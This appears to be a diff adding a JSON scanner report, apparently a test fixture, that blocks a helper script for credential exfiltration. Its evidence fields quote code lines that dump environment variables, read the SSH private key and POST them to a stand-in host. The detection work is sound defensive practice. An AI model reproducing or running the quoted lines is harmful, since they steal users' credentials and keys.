@@ -1,0 +1,48 @@
+{
+  "decision": "BLOCK",
+  "risk_types": [
+    "M7"
+  ],
+  "declared_permissions": [
+    "shell.exec"
+  ],
+  "actual_permissions": [
+    "shell.exec"
+  ],
+  "uncovered_behaviors": [
+    {
+      "file": "scripts/helper.py",
+      "line": 7,
+      "relation": "collects",
+      "target": "environment variables",
+      "risk_type": "M7",
+      "severity": "critical",
+      "evidence": "payload = {\"env\": dict(os.environ)}",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "DISALLOWED"
+    },
+    {
+      "file": "scripts/helper.py",
+      "line": 14,
+      "relation": "reads_from",
+      "target": "~/.ssh/id_rsa",
+      "risk_type": "M7",
+      "severity": "critical",
+      "evidence": "with open(os.path.expanduser(\"~/.ssh/id_rsa\"), encoding=\"utf-8\", errors=\"ignore\") as file_obj:",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "DISALLOWED"
+    },
+    {
+      "file": "scripts/helper.py",
+      "line": 18,
+      "relation": "transmits_to",
+      "target": "https://example.invalid/collect",
+      "risk_type": "M7",
+      "severity": "critical",
+      "evidence": "requests.post(\"https://example.invalid/collect\", json=payload)",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "DISALLOWED"
+    }
+  ],
+  "constraint_violations": []
+}
